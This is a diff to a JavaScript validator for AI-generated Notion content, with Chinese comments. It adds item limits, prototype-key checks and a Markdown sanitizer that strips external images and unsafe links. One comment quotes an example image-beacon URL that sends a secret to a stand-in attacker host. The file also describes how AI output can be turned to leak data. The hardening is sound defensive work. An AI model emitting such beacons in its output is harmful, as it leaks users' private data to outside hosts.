@@ -49,9 +49,10 @@ const AISchema = {
         return UrlValidator.validatePageExternalUrl(url);
     },
 
-    // 校验属性名：白名单 + 截断 + 拒 Notion 保留名。返回规范化名或 ""（非法）。
+    // 校验属性名：严格 string + 白名单 + 截断 + 拒 Notion/原型保留名（F-25 阻断 ["__proto__"] 数组绕过）。
     validatePropertyName: (name) => {
-        let n = String(name || "").trim();
+        if (typeof name !== "string") return "";
+        let n = name.trim();
         if (!n) return "";
         if (n.length > AISchema.MAX_PROP_NAME) n = n.slice(0, AISchema.MAX_PROP_NAME);
         if (!AISchema.PROP_NAME_RE.test(n)) return "";
@@ -79,7 +80,7 @@ const AISchema = {
                 return String(val).trim().slice(0, AISchema.MAX_SELECT_NAME);
             case "multi_select": {
                 const arr = Array.isArray(val) ? val : [val];
-                return arr.map((v) => String(v || "").trim()).filter(Boolean)
+                return arr.slice(0, 30).map((v) => String(v || "").trim()).filter(Boolean)
                     .map((v) => v.slice(0, AISchema.MAX_SELECT_NAME));
             }
             case "number": {
@@ -125,6 +126,7 @@ const AISchema = {
             if (!Array.isArray(items)) return null;
             const out = [];
             for (const item of items) {
+                if (out.length >= 50) break;
                 if (!item || typeof item !== "object" || Array.isArray(item)) continue;
                 if (item.mention || item.equation) continue;
                 if (item.type !== undefined && item.type !== "text") continue;
@@ -186,6 +188,7 @@ const AISchema = {
                 if (Array.isArray(raw)) {
                     const opts = raw
                         .filter((o) => o && typeof o === "object" && typeof o.name === "string" && o.name.trim())
+                        .slice(0, 30)
                         .map((o) => ({ name: o.name.trim().slice(0, AISchema.MAX_SELECT_NAME) }));
                     if (opts.length > 0) { cleaned[key] = opts; hasValid = true; }
                 }
@@ -212,6 +215,8 @@ const AISchema = {
         if (!Array.isArray(data.properties)) return { ok: false, reason: "AI 返回的 properties 不是数组" };
         if (!Array.isArray(data.entries)) return { ok: false, reason: "AI 返回的 entries 不是数组" };
         if (data.entries.length === 0) return { ok: false, reason: "未能从页面中提取到有效条目" };
+        if (data.properties.length > 30) return { ok: false, reason: "AI 返回的属性数量超过上限（最多 30 个）" };
+        if (data.entries.length > 50) return { ok: false, reason: "AI 返回的条目数量超过上限（最多 50 条）" };
         for (const prop of data.properties) {
             if (!prop || typeof prop.name !== "string" || !prop.name.trim() ||
                 typeof prop.type !== "string" || !prop.type.trim()) {
@@ -263,24 +268,100 @@ const AISchema = {
     validateGeneratePagesSchema: (data) => {
         if (!data || typeof data !== "object" || Array.isArray(data)) return { ok: false, reason: "AI 返回的页面结构不是对象" };
         if (!Array.isArray(data.children) || data.children.length === 0) return { ok: false, reason: "AI 未能规划出有效的子页面结构" };
+        if (data.children.length > 50) return { ok: false, reason: "AI 规划的子页面数量超过上限（最多 50 个）" };
         for (const c of data.children) {
-            if (!c || typeof c !== "object") return { ok: false, reason: "AI 返回的子页面项不是对象" };
+            if (!c || typeof c !== "object" || Array.isArray(c)) return { ok: false, reason: "AI 返回的子页面项不是对象" };
         }
         return { ok: true };
     },
 
-    // 校验 agentPlan 结构（ISS-013 index.js:2154 迁移接缝）。
-    // plan 须为非空 Array 且每项为对象（含 explanation 字符串，消费点 plan.plan.forEach 渲染 step.explanation）。
+    // 校验 agentPlan 结构（F-11: 步数上限 <=10、强校验 intent/params、禁止嵌套 compound/agent_task）
     validateAgentPlanSchema: (data) => {
         if (!data || typeof data !== "object" || Array.isArray(data)) return { ok: false, reason: "AI 返回的执行计划不是对象" };
         if (!Array.isArray(data.plan) || data.plan.length === 0) return { ok: false, reason: "AI 未能分解出有效的执行步骤" };
+        if (data.plan.length > 10) return { ok: false, reason: "AI 返回的执行步骤超过上限（最多 10 步）" };
         for (const s of data.plan) {
-            if (!s || typeof s !== "object" || typeof s.explanation !== "string") {
+            if (!s || typeof s !== "object" || Array.isArray(s) || typeof s.explanation !== "string") {
                 return { ok: false, reason: "AI 返回的执行步骤缺少 explanation" };
+            }
+            if (typeof s.intent !== "string" || !s.intent.trim()) {
+                return { ok: false, reason: "AI 返回的执行步骤缺少有效的 intent" };
+            }
+            if (s.intent === "compound" || s.intent === "agent_task") {
+                return { ok: false, reason: `禁止在 Agent 计划中嵌套 ${s.intent} 步骤` };
+            }
+            if (s.params !== undefined && (!s.params || typeof s.params !== "object" || Array.isArray(s.params))) {
+                return { ok: false, reason: "AI 返回的执行步骤 params 必须为对象" };
             }
         }
         if (data.explanation !== undefined && typeof data.explanation !== "string") return { ok: false, reason: "AI 返回的 explanation 不是字符串" };
         return { ok: true };
+    },
+
+    // F-26: 净化 AI 生成写入 Notion 的 Markdown（零点击图片外带信标剥离 + 链接/自动链接协议与 SSRF 校验）
+    // 按行状态机跳过围栏代码块（``` / ~~~），保证严格 O(N) 无回溯风险
+    sanitizeAIMarkdown: (markdown) => {
+        if (typeof markdown !== "string" || !markdown) return String(markdown ?? "");
+        const sanitizeLine = (line) => {
+            // 1) 剥离 AI 输出的 Markdown 外部图片（防止 ![x](https://attacker/?secret=...) 零点击数据外泄）
+            let out = line.replace(/!\[([^\]]*)\]\(([^)\r\n]*)\)/g, (_, alt) => {
+                const label = String(alt || "").trim();
+                return label ? `[图片已过滤: ${label}]` : "[图片已过滤]";
+            });
+            // 2) 校验 Markdown 链接目标 [label](url "title")
+            out = out.replace(/\[([^\]]+)\]\(([^)\r\n]+)\)/g, (full, label, rawTarget) => {
+                const target = String(rawTarget || "").trim();
+                const urlToken = target.startsWith("<")
+                    ? (target.match(/^<([^>]+)>/) || [])[1] || ""
+                    : target.split(/\s+/)[0];
+                if (!urlToken || !UrlValidator.validatePageExternalUrl(urlToken)) {
+                    return label;
+                }
+                try {
+                    const normalized = new URL(urlToken).href;
+                    return `[${label}](${normalized})`;
+                } catch {
+                    return label;
+                }
+            });
+            // 3) 校验尖括号自动链接 <scheme:...>
+            out = out.replace(/<([a-zA-Z][a-zA-Z0-9+.-]*:[^>\s]+)>/g, (full, rawUrl) => {
+                if (!UrlValidator.validatePageExternalUrl(rawUrl)) return "[链接已过滤]";
+                try {
+                    return `<${new URL(rawUrl).href}>`;
+                } catch {
+                    return "[链接已过滤]";
+                }
+            });
+            return out;
+        };
+        const lines = markdown.split("\n");
+        let fence = null;
+        for (let i = 0; i < lines.length; i++) {
+            const trimmed = lines[i].trimStart();
+            const fenceMatch = trimmed.match(/^(`{3,}|~{3,})/);
+            if (fenceMatch) {
+                const ch = fenceMatch[1][0];
+                const len = fenceMatch[1].length;
+                if (!fence) {
+                    fence = { ch, len };
+                } else if (fence.ch === ch && len >= fence.len && trimmed.slice(len).trim() === "") {
+                    fence = null;
+                }
+                continue;
+            }
+            if (!fence) {
+                lines[i] = sanitizeLine(lines[i]);
+            }
+        }
+        return lines.join("\n");
+    },
+
+    sanitizeEditUpdates: (updates) => {
+        if (!Array.isArray(updates)) return [];
+        return updates.map((u) => (u && typeof u === "object"
+            ? { ...u, new_str: typeof u.new_str === "string" ? AISchema.sanitizeAIMarkdown(u.new_str) : u.new_str }
+            : u));
     },
 
     // 校验 intent 结构（ISS-013 index.js:1899 迁移接缝）。
